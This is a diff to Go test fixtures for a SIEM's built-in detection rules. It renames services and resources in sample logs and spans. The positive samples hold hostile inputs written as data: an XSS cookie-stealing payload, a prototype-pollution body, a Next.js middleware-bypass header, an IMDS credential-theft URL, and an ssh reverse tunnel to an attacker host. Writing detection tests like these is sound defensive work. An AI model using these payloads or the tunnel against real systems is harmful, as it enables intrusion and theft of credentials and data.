@@ -243,7 +243,7 @@ func BuiltinRuleTestFixtures() []BuiltinRuleFixture {
 		jwtPos = append(jwtPos, model.LogRecord{
 			Seq:       uint64(i + 1),
 			Timestamp: baseTS + int64(i)*sec,
-			Service:   "increo-prod-api",
+			Service:   "checkout-api",
 			Body:      "JsonWebTokenError: invalid signature on bearer token eyJhbGciOiJub25lIn0",
 			Attrs:     map[string]string{"src_ip": "198.51.100.201"},
 		})
@@ -256,11 +256,11 @@ func BuiltinRuleTestFixtures() []BuiltinRuleFixture {
 			Seq:       uint64(i + 1),
 			Timestamp: baseTS + int64(i)*sec,
 			Service:   "aws-waf",
-			Body:      "AWS WAF BLOCK POST /v1/auth/otp/request (RateLimitOtpRequests)",
+			Body:      "AWS WAF BLOCK POST /v1/auth/otp/request (RateLimitAuthBurst)",
 			Attrs: map[string]string{
 				"src_ip":          "198.51.100.212",
 				"aws.waf.action":  "BLOCK",
-				"aws.waf.rule_id": "RateLimitOtpRequests",
+				"aws.waf.rule_id": "RateLimitAuthBurst",
 				"http.target":     "/v1/auth/otp/request",
 			},
 		})
@@ -303,14 +303,14 @@ func BuiltinRuleTestFixtures() []BuiltinRuleFixture {
 		ecsPos = append(ecsPos, model.LogRecord{
 			Seq:       uint64(i + 1),
 			Timestamp: baseTS + int64(i)*sec,
-			Service:   "increo-prod-api",
+			Service:   "checkout-api",
 			Body:      "ECS Task State Change STOPPED (EssentialContainerExited)",
 			Attrs:     map[string]string{"ecs.stop_code": "EssentialContainerExited"},
 		})
 		ecsNeg = append(ecsNeg, model.LogRecord{
 			Seq:       uint64(i + 1),
 			Timestamp: baseTS + int64(i)*sec,
-			Service:   "increo-prod-api",
+			Service:   "checkout-api",
 			Body:      "ECS Task State Change STOPPED (ServiceSchedulerInitiated)",
 			Attrs:     map[string]string{"ecs.stop_code": "ServiceSchedulerInitiated", "activity_name": "ecs_task_stopped"},
 		})
@@ -322,7 +322,7 @@ func BuiltinRuleTestFixtures() []BuiltinRuleFixture {
 		paymentPos = append(paymentPos, model.LogRecord{
 			Seq:       uint64(i + 1),
 			Timestamp: baseTS + int64(i)*sec,
-			Service:   "increo-prod-api",
+			Service:   "checkout-api",
 			Body:      "payment_failed card_declined",
 			Attrs: map[string]string{
 				"activity_name":  "payment_failed",
@@ -522,12 +522,12 @@ func BuiltinRuleTestFixtures() []BuiltinRuleFixture {
 		{
 			RuleID: "siembox-builtin-021-web-xss-ssti-xxe",
 			PositiveSpans: []model.SpanRecord{{
-				Seq: 1, Timestamp: baseTS, TraceID: "tr-xss", SpanID: "sp-xss", Service: "b2b-platform-web",
+				Seq: 1, Timestamp: baseTS, TraceID: "tr-xss", SpanID: "sp-xss", Service: "storefront-web",
 				Operation: "GET /search", StatusCode: "OK",
 				Attrs: map[string]string{"http.target": "/search?q=%3Cscript%3Ealert(document.cookie)%3C/script%3E"},
 			}},
 			NegativeSpans: []model.SpanRecord{{
-				Seq: 1, Timestamp: baseTS, TraceID: "tr-xss-ok", SpanID: "sp-xss-ok", Service: "b2b-platform-web",
+				Seq: 1, Timestamp: baseTS, TraceID: "tr-xss-ok", SpanID: "sp-xss-ok", Service: "storefront-web",
 				Operation: "GET /search", StatusCode: "OK",
 				Attrs: map[string]string{"http.target": "/search?q=wireless+keyboard"},
 			}},
@@ -535,23 +535,23 @@ func BuiltinRuleTestFixtures() []BuiltinRuleFixture {
 		{
 			RuleID: "siembox-builtin-022-rce-deser-proto-pollution",
 			PositiveLogs: []model.LogRecord{{
-				Seq: 1, Timestamp: baseTS, Service: "b2b-platform-api",
+				Seq: 1, Timestamp: baseTS, Service: "checkout-api",
 				Body: `ValidationPipe rejected payload {"__proto__":{"isAdmin":true}}`,
 			}},
 			NegativeLogs: []model.LogRecord{{
-				Seq: 1, Timestamp: baseTS, Service: "b2b-platform-api",
+				Seq: 1, Timestamp: baseTS, Service: "checkout-api",
 				Body: `POST /v1/merchants/settings 200 OK`,
 			}},
 		},
 		{
 			RuleID: "siembox-builtin-023-nextjs-middleware-ssrf",
 			PositiveSpans: []model.SpanRecord{{
-				Seq: 1, Timestamp: baseTS, TraceID: "tr-next", SpanID: "sp-next", Service: "b2b-platform-web",
+				Seq: 1, Timestamp: baseTS, TraceID: "tr-next", SpanID: "sp-next", Service: "storefront-web",
 				Operation: "GET /dashboard", StatusCode: "OK",
 				Attrs: map[string]string{"http.request.header.x_middleware_subrequest": "middleware:middleware:middleware"},
 			}},
 			NegativeSpans: []model.SpanRecord{{
-				Seq: 1, Timestamp: baseTS, TraceID: "tr-next-ok", SpanID: "sp-next-ok", Service: "b2b-platform-web",
+				Seq: 1, Timestamp: baseTS, TraceID: "tr-next-ok", SpanID: "sp-next-ok", Service: "storefront-web",
 				Operation: "GET /_next/image", StatusCode: "OK",
 				Attrs: map[string]string{"http.target": "/_next/image?url=%2Flogo.png&w=256&q=75"},
 			}},
@@ -564,11 +564,11 @@ func BuiltinRuleTestFixtures() []BuiltinRuleFixture {
 		{
 			RuleID: "siembox-builtin-025-graphql-introspection-batch",
 			PositiveLogs: []model.LogRecord{{
-				Seq: 1, Timestamp: baseTS, Service: "b2b-platform-api",
+				Seq: 1, Timestamp: baseTS, Service: "checkout-api",
 				Body: `POST /graphql unauthenticated IntrospectionQuery {"query":"query IntrospectionQuery { __schema { types { name } } }"}`,
 			}},
 			NegativeLogs: []model.LogRecord{{
-				Seq: 1, Timestamp: baseTS, Service: "b2b-platform-api",
+				Seq: 1, Timestamp: baseTS, Service: "checkout-api",
 				Body: `POST /graphql query GetMerchantOrders completed in 14ms`,
 			}},
 		},
@@ -655,20 +655,20 @@ func BuiltinRuleTestFixtures() []BuiltinRuleFixture {
 		{
 			RuleID: "siembox-builtin-034-app-admin-role-escalation",
 			PositiveLogs: []model.LogRecord{{
-				Seq: 1, Timestamp: baseTS, Service: "b2b-platform-api",
-				Body: "merchant_member_updated role=ADMIN",
+				Seq: 1, Timestamp: baseTS, Service: "checkout-api",
+				Body: "org_role_updated role=ADMIN",
 				Attrs: map[string]string{
-					"activity_name": "merchant_member_updated",
+					"activity_name": "org_role_updated",
 					"role":          "ADMIN",
 					"previous_role": "VIEWER",
 					"actor_id":      "usr_8821",
 				},
 			}},
 			NegativeLogs: []model.LogRecord{{
-				Seq: 1, Timestamp: baseTS, Service: "b2b-platform-api",
-				Body: "merchant_member_updated role=ADMIN (unchanged)",
+				Seq: 1, Timestamp: baseTS, Service: "checkout-api",
+				Body: "org_role_updated role=ADMIN (unchanged)",
 				Attrs: map[string]string{
-					"activity_name": "merchant_member_updated",
+					"activity_name": "org_role_updated",
 					"role":          "ADMIN",
 					"previous_role": "ADMIN",
 					"actor_id":      "usr_8821",
@@ -705,7 +705,7 @@ func BuiltinRuleTestFixtures() []BuiltinRuleFixture {
 		{
 			RuleID: "siembox-builtin-038-imds-cred-theft-sequence",
 			PositiveSpans: []model.SpanRecord{{
-				Seq: 1, Timestamp: baseTS, TraceID: "tr-imds-38", SpanID: "sp-imds-38", Service: "b2b-platform-web",
+				Seq: 1, Timestamp: baseTS, TraceID: "tr-imds-38", SpanID: "sp-imds-38", Service: "storefront-web",
 				Host: "ecs-web-01", Operation: "GET /proxy", StatusCode: "OK",
 				Attrs: map[string]string{"http.target": "http://169.254.169.254/latest/meta-data/iam/security-credentials/ecsTaskExecutionRole"},
 			}},
@@ -714,12 +714,12 @@ func BuiltinRuleTestFixtures() []BuiltinRuleFixture {
 				Host: "ecs-web-01", Body: "sts:GetCallerIdentity invoked using temporary security credentials ASIAXYZ",
 			}},
 			NegativeSpans: []model.SpanRecord{{
-				Seq: 1, Timestamp: baseTS, TraceID: "tr-imds-neg", SpanID: "sp-imds-neg", Service: "b2b-platform-web",
+				Seq: 1, Timestamp: baseTS, TraceID: "tr-imds-neg", SpanID: "sp-imds-neg", Service: "storefront-web",
 				Host: "ecs-web-01", Operation: "GET /api/profile", StatusCode: "OK",
 				Attrs: map[string]string{"http.target": "/api/profile"},
 			}},
 			NegativeLogs: []model.LogRecord{{
-				Seq: 2, Timestamp: baseTS + 20*sec, TraceID: "tr-imds-neg", Service: "b2b-platform-web",
+				Seq: 2, Timestamp: baseTS + 20*sec, TraceID: "tr-imds-neg", Service: "storefront-web",
 				Host: "ecs-web-01", Body: "profile fetched",
 			}},
 		},
@@ -727,12 +727,12 @@ func BuiltinRuleTestFixtures() []BuiltinRuleFixture {
 			RuleID: "siembox-builtin-039-ransomware-backup-wipe",
 			PositiveLogs: []model.LogRecord{{
 				Seq: 1, Timestamp: baseTS, Service: "aws-cloudtrail",
-				Body:  "DeleteDBSnapshot rds:increo-prod-postgres-final",
+				Body:  "DeleteDBSnapshot rds:orders-prod-postgres-final",
 				Attrs: map[string]string{"cloud.event_name": "DeleteDBSnapshot", "user.name": "compromised-ops"},
 			}},
 			NegativeLogs: []model.LogRecord{{
 				Seq: 1, Timestamp: baseTS, Service: "aws-cloudtrail",
-				Body:  "CreateDBSnapshot rds:increo-prod-postgres-nightly",
+				Body:  "CreateDBSnapshot rds:orders-prod-postgres-nightly",
 				Attrs: map[string]string{"cloud.event_name": "CreateDBSnapshot"},
 			}},
 		},
@@ -740,7 +740,7 @@ func BuiltinRuleTestFixtures() []BuiltinRuleFixture {
 			RuleID: "siembox-builtin-040-ssh-tunnel-port-forward",
 			PositiveLogs: []model.LogRecord{{
 				Seq: 1, Timestamp: baseTS, Service: "auditd",
-				Body: "ssh -N -R 0.0.0.0:15432:increo-prod-rds.eu-west-1.rds.amazonaws.com:5432 attacker@198.51.100.99",
+				Body: "ssh -N -R 0.0.0.0:15432:orders-prod-rds.eu-west-1.rds.amazonaws.com:5432 attacker@198.51.100.99",
 			}},
 			NegativeLogs: []model.LogRecord{{
 				Seq: 1, Timestamp: baseTS, Service: "sshd",
